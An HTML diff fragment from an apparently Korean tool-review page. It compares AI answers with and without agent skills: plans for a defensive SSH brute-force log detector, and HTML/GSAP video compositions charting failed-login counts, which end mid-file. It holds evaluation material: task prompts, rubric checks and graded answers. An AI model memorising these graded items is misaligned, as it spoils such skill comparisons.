+Phase 2 (직렬)  통합: cli.py 배선, 전체 pytest
+        │
+Phase 3 (직렬)  실패 건을 소유 워커에게 반송 → 재검증 → 완료
+</code></pre>
+<h2>Phase 0: 코디네이터가 직접 수행 (워커 투입 전)</h2>
+<p>생성물:
+1. 레이아웃: <code>src/secdetect/{models,parser,detector,allowlist,report,cli}.py</code>, <code>tests/</code>, <code>tests/fixtures/</code>
+2. <code>models.py</code> (계약의 핵심):
+   ```python
+   @dataclass(frozen=True)
+   class AuthEvent:
+       ts: datetime            # tz-aware
+       host: str
+       process: str
+       kind: str               # "failed_login" | "invalid_user" | "accepted_login" | "other"
+       user: str | None
+       src_ip: str | None
+       lineno: int
+       raw: str</p>
+<p>@dataclass(frozen=True)
+   class Rule:
+       name: str
+       kinds: frozenset[str]
+       window_seconds: int
+       threshold: int          # count &gt;= threshold이면 발동</p>
+<p>@dataclass(frozen=True)
+   class Finding:
+       rule: str
+       src_ip: str
+       window_start: datetime
+       window_end: datetime
+       count: int
+       users: tuple[str, ...]
+       linenos: tuple[int, ...]
+   <code>``
+3. 함수 시그니처 (본문은</code>raise NotImplementedError<code>):
+   -</code>parse_lines(lines: Iterable[str], year: int, tz: tzinfo) -&gt; Iterator[AuthEvent]<code>-</code>detect(events: Iterable[AuthEvent], rule: Rule) -&gt; list[Finding]<code>-</code>Allowlist.from_file(path) -&gt; Allowlist<code>,</code>Allowlist.is_allowed(ip: str) -&gt; bool<code>-</code>build_report(findings, meta: dict) -&gt; dict<code>,</code>write_report(report, path|None)<code>4. **미리 내려둘 결정** (워커가 각자 다르게 해석하지 않도록):
+   - syslog 시각에는 연도가 없으므로</code>year<code>를 인자로 받고, 연말/연초 롤오버는 이전 줄보다 월이 작아지면 연도 +1로 처리
+   - 윈도우 경계:</code>[t - window, t]<code>닫힌 구간, 임계값은</code>&gt;=<code>- 한 연속 burst당 Finding 1건. 윈도우 내 카운트가 임계값 아래로 내려갔다가 다시 넘으면 새 Finding
+   - 탐지기는 입력을 ts 기준으로 정렬한 뒤 처리하고, 키는</code>src_ip<code>- 허용 IP는 탐지 **전에** 이벤트에서 제외하고, 제외 건수는</code>meta.skipped_allowlisted<code>에 기록
+   - 허용 목록 형식: 한 줄에 IP 또는 CIDR,</code>#<code>주석, 빈 줄 무시, IPv4/IPv6 모두 지원, 잘못된 줄은 줄 번호가 포함된</code>ValueError<code>- 파싱 불가 줄은 예외 없이</code>kind="other"<code>로 보존하거나 건너뛰고, 건너뛴 수는</code>meta.unparsed_lines<code>에 기록
+5. JSON 출력 스키마(</code>docs/schema.md<code>):</code>{"meta": {...}, "findings": [{"rule","src_ip","window_start","window_end","count","users","linenos"}]}<code>. 시각은 ISO 8601.
+6. 공용 픽스처:</code>tests/fixtures/auth_sample.log<code>(실패 로그인 burst, 정상 로그인, 알 수 없는 줄, 연말 롤오버 포함)와</code>allowlist.txt`</p>
+<h2>Phase 1: 병렬 (각 워커는 독립 브랜치/worktree)</h2>
+<table>
+<thead>
+<tr>
+<th>워커</th>
+<th>소유 파일</th>
+<th>입력</th>
+<th>완료 기준</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>W-A 파서</strong></td>
+<td><code>parser.py</code></td>
+<td>models.py, 샘플 로그, 위 결정 사항</td>
+<td><code>Failed password</code>, <code>Invalid user</code>, <code>Accepted ...</code>, IPv6, <code>last message repeated</code>, 연도 롤오버 처리. 임의 입력에도 예외 없음</td>
+</tr>
+<tr>
+<td><strong>W-B 탐지기</strong></td>
+<td><code>detector.py</code></td>
+<td>models.py, 경계/burst 규칙</td>
+<td>deque 기반 O(n) 슬라이딩 윈도우, 입력 정렬, burst 중복 억제, 빈 입력 처리</td>
+</tr>
+<tr>
+<td><strong>W-C 허용목록+출력</strong></td>
+<td><code>allowlist.py</code>, <code>report.py</code></td>
+<td>models.py, <code>docs/schema.md</code></td>
+<td><code>ipaddress</code> 모듈로 CIDR 매칭, 오류 줄 번호 보고, 스키마대로 직렬화(datetime→ISO, tuple→list)</td>
+</tr>
+<tr>
+<td><strong>W-D 테스트</strong></td>
+<td><code>tests/test_*.py</code></td>
+<td><strong>models.py와 시그니처, 결정 사항만</strong> (구현 코드는 보지 않음)</td>
+<td>모듈별 단위 테스트 + 경계값 테스트(정확히 임계값, 윈도우 경계, 정렬 안 된 입력, 허용 CIDR 경계, 스키마 검증)</td>
+</tr>
+</tbody>
+</table>
+<p>참고:
+- W-C는 두 모듈 모두 작아서 한 워커로 묶는다. 에이전트를 더 쪼개면 조율 비용이 이득보다 커진다.
+- W-D는 구현이 끝나기 전에는 테스트가 NotImplementedError로 실패하는 것이 정상이다.</p>
+<h3>각 워커에 넘기는 프롬프트 구성</h3>
+<ol>
+<li>목표 한 문장과 소유 파일 목록 (이 외 수정 금지)</li>
+<li><code>models.py</code>, 해당 함수 시그니처, Phase 0의 결정 사항 (전문 첨부)</li>
+<li>완료 기준과 실행할 명령 (<code>pytest tests/test_&lt;모듈&gt;.py</code> 등)</li>
+<li>계약이 모호하거나 틀려 보이면 임의로 해석하지 말고 <strong>질문 목록으로 반환</strong>할 것</li>
+<li>반환 형식 고정:
+   ```</li>
+<li>변경 파일:</li>
+<li>구현 요약 (5줄 이내):</li>
+<li>실행한 명령과 결과:</li>
+<li>계약 해석상의 가정/의문:</li>
+<li>알려진 한계:
+   ```</li>
+</ol>
+<h2>Phase 2: 통합 (직렬)</h2>
+<ol>
+<li>병합 순서: W-C → W-A → W-B → W-D. 파일이 겹치지 않아 충돌은 없어야 하며, 충돌이 나면 소유권 위반이므로 원인을 추적한다.</li>
+<li>코디네이터가 <code>cli.py</code>를 작성한다. 파이프라인은 <code>parse → allowlist 필터 → detect → build_report → write_report</code>이고, 옵션은 <code>--log</code>, <code>--allowlist</code>, <code>--window</code>, <code>--threshold</code>, <code>--year</code>, <code>--out</code>이다.</li>
+<li>코디네이터 또는 W-D가 e2e 테스트를 추가한다. <code>auth_sample.log</code>를 CLI로 돌려 출력 JSON을 스키마와 기대값에 대해 검증한다.</li>
+<li>전체 <code>pytest</code>를 직접 실행한다.</li>
+</ol>
+<h2>Phase 3: 실패 처리</h2>
+<ul>
+<li>실패를 원인별로 분류해 소유 워커에게 <strong>실패 로그와 재현 명령</strong>을 담아 반송한다.</li>
+<li>구현 버그 → 해당 구현 워커</li>
+<li>테스트 오류 → W-D</li>
+<li>계약 모호 → 코디네이터가 결정을 문서에 추가하고 관련 워커 전원에게 통보</li>
+<li>수정 라운드는 최대 2회로 제한한다. 그래도 안 풀리면 코디네이터가 직접 수정한다.</li>
+</ul>
+<h2>결과 취합 체크리스트</h2>
+<ul>
+<li>[ ] <code>pytest</code> 전체 통과 (코디네이터가 직접 실행)</li>
+<li>[ ] 워커별 가정/한계 보고를 모아 <code>README</code>의 "알려진 한계"에 반영</li>
+<li>[ ] 임계값 정확히 일치, 허용 IP 제외, 파싱 불가 줄 포함 입력의 e2e JSON이 스키마와 일치</li>
+<li>[ ] 소유권 위반(타 워커 파일 수정) 없음, <code>git diff --stat</code>으로 확인</li>
+</ul></div><div class='col'><h4>스킬 적용</h4><h1>보안 로그 탐지 도구: 코디네이터/워커 분할 계획</h1>
+<p>핵심 원칙은 <strong>계약(타입·인터페이스)을 먼저 고정하고, 파일 소유권이 겹치지 않게 나눈 뒤 병렬로 돌리는 것</strong>입니다. 실제 Orca 명령과 플래그는 실행 직전에 <code>ORCA skills get orchestration</code>으로 확인하고, 아래는 역할과 순서 중심으로 적었습니다.</p>
+<h2>1. 모듈 구조와 파일 소유권</h2>
+<pre><code>secdetect/
+  models.py      # LoginEvent, Alert (코디네이터 소유, 이후 동결)
+  parser.py      # (a) W1
+  detector.py    # (b) W2
+  allowlist.py   # (c) W3
+  report.py      # (d) W4
+  pipeline.py    # 통합 (Phase 2, 코디네이터)
+  cli.py         # 통합 (Phase 2, 코디네이터)
+tests/
+  test_parser.py / test_detector.py / test_allowlist.py / test_report.py   # 각 모듈 워커
+  test_e2e.py, fixtures/*.log, golden/*.json                               # W5
+</code></pre>
+<p>각 워커는 자기 파일만 수정합니다. <code>models.py</code>를 바꿔야 하면 직접 고치지 않고 코디네이터에게 <code>ask</code>합니다.</p>
+<h2>2. Phase 0: 코디네이터 단독 (순차, 선행 필수)</h2>
+<p>워커를 띄우기 전에 아래를 만들어 커밋합니다. 이게 병렬 작업의 기반입니다.</p>
+<ol>
+<li><code>pyproject.toml</code>과 패키지 뼈대, pytest 설정.</li>
+<li><code>models.py</code>의 계약:
+   ```python
+   @dataclass(frozen=True)
+   class LoginEvent:
+       ts: datetime          # tz-aware (UTC 기준)
+       host: str
+       service: str          # "sshd" 등
+       outcome: Literal["failure", "success", "invalid_user"]
+       user: str | None
+       ip: str | None
+       raw: str</li>
+</ol>
+<p>@dataclass(frozen=True)
+   class Alert:
+       rule: str             # "brute_force", "password_spray"
+       ip: str
+       first_seen: datetime
+       last_seen: datetime
+       count: int
+       users: list[str]
+       severity: str
+   <code>``
+3. 함수 시그니처 (본문은</code>NotImplementedError<code>):
+   -</code>parse_lines(lines: Iterable[str], year: int, tz=UTC) -&gt; Iterator[LoginEvent]<code>-</code>detect(events: Iterable[LoginEvent], rules: list[Rule]) -&gt; list[Alert]<code>-</code>Allowlist.from_file(path)<code>및</code>Allowlist.is_allowed(ip: str) -&gt; bool<code>(CIDR 지원)
+   -</code>render(alerts, meta) -&gt; str<code>(JSON)
+4. 정책 결정을 문서(</code>CONTRACT.md<code>)에 못 박습니다.
+   - auth.log에는 연도가 없으므로</code>--year<code>인자를 받고 기본값은 현재 연도로 합니다.
+   - 허용 IP 필터는 **탐지 전에 이벤트 단계에서** 적용합니다 (pipeline 책임).
+   - 파싱 불가 라인은 예외 없이 건너뛰고 건수만 센 뒤 meta에 기록합니다.
+   - 윈도우 경계는</code>[t - W, t]<code>포함으로 하고, 한 버스트당 알림 1건(쿨다운)으로 중복을 제거합니다.
+   - JSON 스키마는</code>{"meta": {...}, "alerts": [...]}<code>이고 필드는 위 Alert와 동일하며 시간은 ISO8601입니다.
+5. 대표 샘플</code>tests/fixtures/sample_auth.log`를 소량 만듭니다. Failed/Accepted/Invalid user/IPv6/사용자명에 공백이 있는 케이스를 넣습니다.</p>
+<h2>3. Phase 1: 병렬 5개 워커 (서로 의존 없음)</h2>
+<p>각 워커는 별도 worktree와 브랜치에서 작업합니다.</p>
+<table>
+<thead>
+<tr>
+<th>워커</th>
+<th>담당</th>
+<th>핵심 요구</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>W1 parser</td>
+<td><code>parser.py</code> + <code>test_parser.py</code></td>
+<td>sshd의 Failed password, Invalid user, Accepted(password/publickey), 연도·타임존 처리, 깨진 라인 스킵</td>
+</tr>
+<tr>
+<td>W2 detector</td>
+<td><code>detector.py</code> + <code>test_detector.py</code></td>
+<td><code>deque</code> 기반 sliding window로 IP별 N회 실패/W초 탐지, 다중 사용자 시도(spray) 규칙, 쿨다운, 정렬 안 된 입력 처리, 경계값 테스트</td>
+</tr>
+<tr>
+<td>W3 allowlist</td>
+<td><code>allowlist.py</code> + <code>test_allowlist.py</code></td>
+<td>파일 형식(한 줄당 IP/CIDR, <code>#</code> 주석, 빈 줄), IPv4/IPv6, 잘못된 항목 오류 메시지 (<code>ipaddress</code> 모듈 사용)</td>
+</tr>
+<tr>
+<td>W4 report</td>
+<td><code>report.py</code> + <code>test_report.py</code></td>
+<td>스키마대로 직렬화, 결정적 정렬, datetime ISO 변환, JSON Schema 검증 테스트</td>
+</tr>
+<tr>
+<td>W5 e2e tests</td>
+<td><code>fixtures/</code>, <code>golden/</code>, <code>test_e2e.py</code></td>
+<td>계약만 보고 가상 시나리오 로그와 <strong>손으로 계산한 기대 JSON</strong> 작성. 통합 전까지는 <code>xfail</code> 처리</td>
+</tr>
+</tbody>
+</table>
+<p>W2는 <code>LoginEvent</code> 객체를 직접 만들어 테스트하므로 W1을 기다리지 않습니다. W5는 구현이 아니라 명세에서 기대값을 도출하기 때문에 독립적으로 진행됩니다.</p>
+<h3>워커에게 넘기는 프롬프트 구성</h3>
+<ol>
+<li><strong>목표</strong>: 한 문장.</li>
+<li><strong>수정 가능 파일</strong>: 소유 파일 목록. 그 외 수정은 금지합니다.</li>
+<li><strong>계약</strong>: <code>models.py</code>와 <code>CONTRACT.md</code> 경로, 그리고 해당 모듈의 시그니처.</li>
+<li><strong>수락 기준</strong>: 예) <code>pytest tests/test_detector.py -q</code>가 통과하고 <code>ruff check</code>에 오류가 없어야 함.</li>
+<li><strong>금지 사항</strong>: 계약 변경, 다른 모듈 구현, 새 의존성 추가 (필요하면 <code>ask</code>).</li>
+<li><strong>완료 보고 형식</strong>: 브랜치/커밋 해시, 변경 파일, 테스트 실행 결과 요약, 계약 해석상 가정과 편차.</li>
+<li><strong>막혔을 때</strong>: 계약이 모호하면 추측하지 말고 <code>ask</code>로 질문합니다.</li>
+</ol>
+<h2>4. Phase 2: 순차 통합 (코디네이터)</h2>
+<ol>
+<li>완료된 브랜치를 의존 없는 순서로 머지합니다: <code>allowlist → report → parser → detector → e2e</code>.</li>
+<li>머지 후 매번 <code>pytest</code>를 직접 돌립니다. 워커의 "통과했다"는 보고를 그대로 믿지 않습니다.</li>
+<li><code>pipeline.py</code>를 작성합니다: <code>parse → allowlist 필터 → detect → render</code>.</li>
+<li><code>cli.py</code>를 작성합니다: <code>--log</code>, <code>--allowlist</code>, <code>--year</code>, <code>--threshold</code>, <code>--window</code>, <code>--output</code>.</li>
+<li>W5의 <code>xfail</code>을 해제하고 e2e를 실행합니다.</li>
+</ol>
+<h2>5. Phase 3: 검증과 수정</h2>
+<ul>
+<li>e2e 실패는 원인 모듈의 워커에게 재작업 태스크로 되돌립니다 (실패 로그와 기대값을 첨부). 작은 수정이면 코디네이터가 직접 합니다.</li>
+<li>선택 사항으로, 다른 종류의 에이전트(예: Codex)를 리뷰 워커로 붙입니다. 범위는 탐지 누락(윈도우 경계, 시간 역순 로그), IPv6, 허용 IP 우회 가능성이며, 읽기 전용으로 두고 findings만 보고하게 합니다.</li>
+</ul>
+<h2>6. 의존 관계 (DAG)</h2>
+<pre><code>P0(계약) ─┬─ W1 parser ───┐
+          ├─ W2 detector ─┤
+          ├─ W3 allowlist ┼─► P2(머지+pipeline/cli) ─► e2e ─► P3(리뷰/수정)
+          ├─ W4 report ───┤
+          └─ W5 e2e tests ┘
+</code></pre>
+<h2>7. 결과 수집과 조정</h2>
+<ul>
+<li>워커 결과는 <code>worker_done</code> 보고로 받고, 코디네이터가 항목별 체크리스트(브랜치, 테스트, 편차)로 정리합니다.</li>
+<li>워커의 <code>ask</code>는 계약 관련이면 코디네이터가 결정하고, 같은 결정을 <code>CONTRACT.md</code>에 반영한 뒤 영향받는 다른 워커에게도 알립니다.</li>
+<li>워커가 시간 내에 끝나지 않거나 응답이 없으면 상태를 확인하고, 필요하면 같은 범위를 새 워커에 재배정합니다.</li>
+<li>최종 산출물은 통합 브랜치의 전체 <code>pytest</code> 통과, 샘플 로그에 대한 CLI 실행 결과 JSON, 미해결 가정 목록입니다.</li>
+</ul>
+<h2>8. 주의할 위험</h2>
+<ul>
+<li><strong>계약 드리프트</strong>: <code>models.py</code> 동결과 <code>ask</code> 경로로 막습니다.</li>
+<li><strong>머지 충돌</strong>: 파일 소유권 분리와 worktree 분리로 막습니다. 공유 파일은 코디네이터만 수정합니다.</li>
+<li><strong>테스트가 구현을 따라가는 문제</strong>: W5의 기대값은 구현 코드가 아니라 명세에서 손으로 도출합니다.</li>
+<li><strong>시간 처리 버그</strong>: 연도 경계(12월→1월)와 타임존은 W1이 반드시 테스트해야 하며, 리뷰에서 한 번 더 확인합니다.</li>
+</ul></div></div></details><p class='src'><a href='https://github.com/stablyai/orca'>https://github.com/stablyai/orca</a></p></div></section><section class='detail' id='d9' role='dialog' aria-modal='true' aria-labelledby='h9'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>9위 · CLI · TypeScript</div><h2 id='h9'>hyperframes<span class='own'>heygen-com</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>107.4k</b></span><span class='wk' title='이번 주 늘어난 스타'>+9k 이번 주</span></div></div><button class='pin' data-name='heygen-com/hyperframes' data-kw='[&quot;create&quot;, &quot;edit&quot;, &quot;editor&quot;, &quot;footage&quot;, &quot;heygen&quot;, &quot;html&quot;, &quot;hyperframes&quot;, &quot;mp4&quot;, &quot;open-source&quot;, &quot;remake&quot;, &quot;render&quot;, &quot;studio&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>HTML 파일과 data 속성으로 영상을 정의해 MP4 로 렌더하는 Apache 2.0 프레임워크다. CLI 로 직접 쓰거나 Claude Code, Codex, Cursor 등에 스킬로 설치해 에이전트가 영상을 만들게 한다. HeyGen 의 무료 Studio 앱과 브라우저판도 있다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>npx hyperframes init, preview, render 로 만들기</li><li>npx skills add heygen-com/hyperframes 로 스킬 설치</li><li>Claude Code 와 Codex 플러그인 마켓플레이스 지원</li><li>약 450개 블록·컴포넌트를 hyperframes add 로 추가</li><li>클라우드 렌더와 AWS Lambda 렌더</li><li>Node 22.19 이상과 FFmpeg 필요</li></ul><div class='apply' data-name='heygen-com/hyperframes'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig same'><b>±0</b><span>차이 없음</span></div><div class='hl'>체크 3/4 → 3/4 (통과 수 같음), 출력 토큰 3,085 → 5,570</div><div class='bars'><span>스킬 없이</span><span class='tr'><i style='width:75%'></i></span><b>3/4</b><span>스킬 적용</span><span class='tr'><i class='af' style='width:75%'></i></span><b>3/4</b></div></div><ul class='ck'><li class='ckh'><span>체크 항목</span><span>전</span><span>후</span><span>변화</span></li><li><span>10초·1920x1080 규격이 컴포지션에 명시된다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: `data-composition-id=&quot;main&quot; data-start=&quot;0&quot; data-duration=&quot;10&quot; data-width=&quot;1920&quot; data-height=&quot;1080&quot;`. 스킬 적용: 루트 index.html에 같은 속성이 같은 값으로 있음.</p></details></li><li><span>제목 장면(0~3초)과 차트 장면(3~10초)이 시간 속성으로 나뉜다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: `id=&quot;title-scene&quot; data-start=&quot;0&quot; data-duration=&quot;3&quot;`, `id=&quot;chart-scene&quot; data-start=&quot;3&quot; data-duration=&quot;7&quot;`. 스킬 적용: `id=&quot;title&quot; ... data-start=&quot;0&quot; data-duration=&quot;3&quot;`, `id=&quot;chart&quot; ... data-start=&quot;3&quot; data-duration=&quot;7&quot;`.</p></details></li><li><span>세 IP 와 횟수(142, 88, 31)가 정확히 들어가고 막대 길이가 비례한다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: `data-v=&quot;142&quot;`, `88`, `31`을 쓰고 막대 폭을 `(v / MAX * 100) + &quot;%&quot;`로 계산해 비례한다. 스킬 적용: `.b1 { width: 1000px }`, `.b2 { width: 620px }`, `.b3 { width: 218px }`이고 88/142×1000≈620, 31/142×1000≈218로 맞다. 다만 스킬 적용 답은 chart.html이 중간에 잘려 카운터 스크립트가 끝나지 않았다. 값은 `[[&quot;1&quot;, 142], [&quot;2&quot;, 88], [&quot;3&quot;, 31]]`로 확인된다.</p></details></li><li><span>렌더 명령(초기화·미리보기·렌더)이 구체적이다</span><span class='dot n'>✕</span><span class='dot n'>✕</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: 렌더 명령 `npx hyperframes render --output ssh-bruteforce.mp4` 하나만 있고 초기화·미리보기 명령이 없다. 스킬 적용: &quot;렌더 전에 `check` 로 검증하세요&quot;라는 언급뿐이고, 출력이 잘려 렌더 명령 섹션이 아예 없다.</p></details></li></ul><div class='cost'><div><b>계속 쓸까</b>통과 수가 같고 출력이 늘어 이 과제만으로는 근거 없음</div><div><b>출력 길이 (비용 참고)</b>3,085 → 5,570 토큰 (+81%)</div><div><b>한계</b>렌더는 실행하지 못했고 스킬 쪽은 출력이 중간에 잘려 렌더 명령이 없었음(길이 제한 영향 가능). 1회 실행.</div><div><b>방법</b>같은 모델·같은 과제로 스킬 없이 한 번, 넣고 한 번. 채점기는 어느 쪽이 스킬인지 모름</div></div><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>HTML 영상 지침이 있으면 보안 분석 결과를 설명하는 짧은 영상을 렌더 가능한 컴포지션으로 더 정확하게 만든다.</span><b>과제</b><span>탐지 결과 상위 3개 IP 를 보여 주는 10초 1920x1080 영상 컴포지션과 렌더 명령을 낸다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>10초·1920x1080 규격 명시</li><li>제목·차트 장면의 시간 구분</li><li>IP·횟수 정확성과 막대 비례</li><li>초기화·미리보기·렌더 명령</li></ul></span><b>통과 기준</b><span>체크 통과 수가 늘면 좋아진 것</span><b>측정 안 될 때</b><span>측정이 안 되면 README 근거로 정적 점검</span></div></details><details><summary>실험 과제 원문</summary><p class='muted'>SSH 무차별 대입 탐지 결과(상위 3개 IP: 203.0.113.5 실패 142회, 198.51.100.7 실패 88회, 192.0.2.44 실패 31회)를 보여 주는 10초 길이 1920x1080 MP4 영상을 만들려 한다. 제목 장면(0~3초)과 막대 차트 장면(3~10초)으로 구성한다. 렌더 가능한 HTML 컴포지션 파일 내용과 렌더 명령을 제시하라.</p></details><details><summary>전·후 답 원문 나란히 보기</summary><div class='cols'><div class='col'><h4>스킬 없이</h4><p>아래는 HyperFrames 형식(<code>data-composition-id</code>, <code>data-start</code>, <code>data-duration</code>, GSAP 타임라인 등록)을 가정하고 작성한 <code>index.html</code>입니다. 직접 렌더해 검증하지는 못했습니다.</p>
+<h2><code>index.html</code></h2>
+<pre><code class="language-html">&lt;!DOCTYPE html&gt;
+&lt;html lang=&quot;ko&quot;&gt;
+&lt;head&gt;
+&lt;meta charset=&quot;UTF-8&quot; /&gt;
+&lt;script src=&quot;https://cdn.jsdelivr.net/npm/gsap@3.12.5/dist/gsap.min.js&quot;&gt;&lt;/script&gt;
+&lt;style&gt;
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  html, body { width: 1920px; height: 1080px; background: #0b1220; overflow: hidden; }
+  body { font-family: &quot;Noto Sans KR&quot;, &quot;Pretendard&quot;, sans-serif; color: #e6edf7; }
+
+  #root { position: relative; width: 1920px; height: 1080px; background: #0b1220; }
+  .scene { position: absolute; inset: 0; }
+
+  /* 장면 1: 제목 */
+  #title-scene { display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 28px; }
+  #title-scene h1 { font-size: 104px; font-weight: 800; letter-spacing: -2px; }
+  #title-scene p  { font-size: 44px; color: #7f93b2; }
+  .accent { color: #ff5d5d; }
+
+  /* 장면 2: 차트 */
+  #chart-scene { padding: 110px 140px; }
+  #chart-scene h2 { font-size: 64px; font-weight: 700; margin-bottom: 14px; }
+  #chart-scene .sub { font-size: 30px; color: #7f93b2; margin-bottom: 90px; }
+
+  .row { display: flex; align-items: center; margin-bottom: 70px; }
+  .label { width: 380px; font-size: 42px; font-family: &quot;JetBrains Mono&quot;, monospace; }
+  .track { position: relative; width: 1100px; height: 90px; background: #141d30; border-radius: 12px; }
+  .bar { height: 100%; width: 0; border-radius: 12px; }
+  .bar.b1 { background: linear-gradient(90deg, #ff5d5d, #ff8a5d); }
+  .bar.b2 { background: linear-gradient(90deg, #ffb020, #ffd25d); }
+  .bar.b3 { background: linear-gradient(90deg, #3ba7ff, #6fc8ff); }
+  .value { margin-left: 30px; font-size: 46px; font-weight: 700; min-width: 200px; }
+&lt;/style&gt;
+&lt;/head&gt;
+&lt;body&gt;
+&lt;div id=&quot;root&quot;
+     data-composition-id=&quot;main&quot;
+     data-start=&quot;0&quot; data-duration=&quot;10&quot;
+     data-width=&quot;1920&quot; data-height=&quot;1080&quot;&gt;
+
+  &lt;!-- 0~3초: 제목 --&gt;
+  &lt;div id=&quot;title-scene&quot; class=&quot;scene clip&quot;
+       data-start=&quot;0&quot; data-duration=&quot;3&quot; data-track-index=&quot;0&quot;&gt;
+    &lt;h1&gt;SSH &lt;span class=&quot;accent&quot;&gt;무차별 대입&lt;/span&gt; 탐지 결과&lt;/h1&gt;
+    &lt;p&gt;로그인 실패 횟수 상위 3개 IP&lt;/p&gt;
+  &lt;/div&gt;
+
+  &lt;!-- 3~10초: 막대 차트 --&gt;
+  &lt;div id=&quot;chart-scene&quot; class=&quot;scene clip&quot;
+       data-start=&quot;3&quot; data-duration=&quot;7&quot; data-track-index=&quot;1&quot;&gt;
+    &lt;h2&gt;상위 3개 공격 IP&lt;/h2&gt;
+    &lt;div class=&quot;sub&quot;&gt;SSH 로그인 실패 횟수&lt;/div&gt;
+
+    &lt;div class=&quot;row&quot;&gt;
+      &lt;div class=&quot;label&quot;&gt;203.0.113.5&lt;/div&gt;
+      &lt;div class=&quot;track&quot;&gt;&lt;div class=&quot;bar b1&quot; data-v=&quot;142&quot;&gt;&lt;/div&gt;&lt;/div&gt;
+      &lt;div class=&quot;value&quot; data-v=&quot;142&quot;&gt;0회&lt;/div&gt;
+    &lt;/div&gt;
+    &lt;div class=&quot;row&quot;&gt;
+      &lt;div class=&quot;label&quot;&gt;198.51.100.7&lt;/div&gt;
+      &lt;div class=&quot;track&quot;&gt;&lt;div class=&quot;bar b2&quot; data-v=&quot;88&quot;&gt;&lt;/div&gt;&lt;/div&gt;
+      &lt;div class=&quot;value&quot; data-v=&quot;88&quot;&gt;0회&lt;/div&gt;
+    &lt;/div&gt;
+    &lt;div class=&quot;row&quot;&gt;
+      &lt;div class=&quot;label&quot;&gt;192.0.2.44&lt;/div&gt;
+      &lt;div class=&quot;track&quot;&gt;&lt;div class=&quot;bar b3&quot; data-v=&quot;31&quot;&gt;&lt;/div&gt;&lt;/div&gt;
+      &lt;div class=&quot;value&quot; data-v=&quot;31&quot;&gt;0회&lt;/div&gt;
+    &lt;/div&gt;
+  &lt;/div&gt;
+&lt;/div&gt;
+
+&lt;script&gt;
+  window.__timelines = window.__timelines || {};
+  const tl = gsap.timeline({ paused: true });
+  const MAX = 142;
+
+  // 장면 1: 제목 (0~3초)
+  tl.from(&quot;#title-scene h1&quot;, { opacity: 0, y: 40, duration: 0.8, ease: &quot;power3.out&quot; }, 0.1)
+    .from(&quot;#title-scene p&quot;,  { opacity: 0, y: 30, duration: 0.8, ease: &quot;power3.out&quot; }, 0.5)
+    .to(&quot;#title-scene&quot;,      { opacity: 0, duration: 0.4, ease: &quot;power1.in&quot; }, 2.6);
+
+  // 장면 2: 차트 (3~10초)
+  tl.from(&quot;#chart-scene h2, #chart-scene .sub&quot;, { opacity: 0, y: 30, duration: 0.7, stagger: 0.15 }, 3.1);
+
+  document.querySelectorAll(&quot;#chart-scene .row&quot;).forEach((row, i) =&gt; {
+    const bar = row.querySelector(&quot;.bar&quot;);
+    const val = row.querySelector(&quot;.value&quot;);
+    const v = +bar.dataset.v;
+    const start = 3.8 + i * 0.5;
+    const counter = { n: 0 };
+
+    tl.from(row, { opacity: 0, x: -40, duration: 0.5, ease: &quot;power2.out&quot; }, start - 0.2);
+    tl.to(bar, { width: (v / MAX * 100) + &quot;%&quot;, duration: 1.6, ease: &quot;power3.out&quot; }, start);
+    tl.to(counter, {
+      n: v, duration: 1.6, ease: &quot;power3.out&quot;,
+      onUpdate: () =&gt; { val.textContent = Math.round(counter.n) + &quot;회&quot;; }
+    }, start);
+  });
+
+  window.__timelines[&quot;main&quot;] = tl;
+&lt;/script&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<h2>렌더 명령</h2>
+<pre><code class="language-bash">npx hyperframes render --output ssh-bruteforce.mp4
+</code></pre>
+<ul>
+<li>결과물은 1920×1080, 10초 길이의 MP4입니다.</li>
+<li>옵션 이름이 버전에 따라 다를 수 있으니, 오류가 나면 <code>npx hyperframes render --help</code>로 확인하세요.</li>
+<li>한글 폰트(Noto Sans KR 등)가 시스템에 설치되어 있어야 글자가 깨지지 않습니다.</li>
+</ul></div><div class='col'><h4>스킬 적용</h4><p>아래 세 파일로 구성한 프로젝트입니다. 이 환경에서는 실제로 실행해 보지 못했으므로, 렌더 전에 <code>check</code> 로 검증하세요.</p>
+<h2>프로젝트 구조</h2>
+<pre><code>ssh-report/
+├─ index.html
+└─ compositions/
+   ├─ title.html
+   └─ chart.html
+</code></pre>
+<h2><code>index.html</code> (루트, 총 10초)</h2>
+<pre><code class="language-html">&lt;!doctype html&gt;
+&lt;html lang=&quot;ko&quot;&gt;
+&lt;head&gt;
+  &lt;meta charset=&quot;utf-8&quot; /&gt;
+  &lt;script src=&quot;https://cdn.jsdelivr.net/npm/gsap@3.12.5/dist/gsap.min.js&quot;&gt;&lt;/script&gt;
+  &lt;style&gt;
+    html, body { margin: 0; background: #0b0f17; }
+    #root { position: relative; width: 1920px; height: 1080px; overflow: hidden; }
+    .scene { position: absolute; inset: 0; }
+  &lt;/style&gt;
+&lt;/head&gt;
+&lt;body&gt;
+  &lt;div id=&quot;root&quot;
+       data-composition-id=&quot;main&quot;
